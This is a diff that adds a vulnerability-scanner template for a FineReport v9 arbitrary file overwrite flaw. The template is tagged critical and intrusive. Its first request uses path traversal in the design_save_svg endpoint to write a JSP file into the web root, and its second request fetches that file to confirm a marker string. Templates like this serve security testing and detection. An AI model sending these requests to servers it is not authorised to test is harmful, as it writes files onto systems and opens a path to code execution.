@@ -1,0 +1,40 @@
+id: fine-report-v9-file-upload
+name: FineReport v9 Arbitrary File Overwrite
+author: SleepingBag945
+severity: critical
+description: FineReport ( A business intelligence (BI) and reporting software ) is vulnerable to Arbitrary File Overwrite.
+tags:
+- finereport
+- fileupload
+- intrusive
+- vuln
+- nuclei
+references:
+- https://github.com/NHPT/WebReportV9Exp/blob/main/WebReport_Exp.
+info:
+  imported-from: nuclei
+variables:
+  string: PocxNXcn
+  filename: a8QXDLDm
+requests:
+- raw:
+  - 'POST /WebReport/ReportServer?op=svginit&cmd=design_save_svg&filePath=chartmapsvg/../../../../WebReport/a8QXDLDm.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: text/xml;charset=UTF-8
+
+
+    {"__CONTENT__":"PocxNXcn","__CHARSET__":"UTF-8"}'
+  - 'GET /WebReport/a8QXDLDm.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body_2, "PocxNXcn")
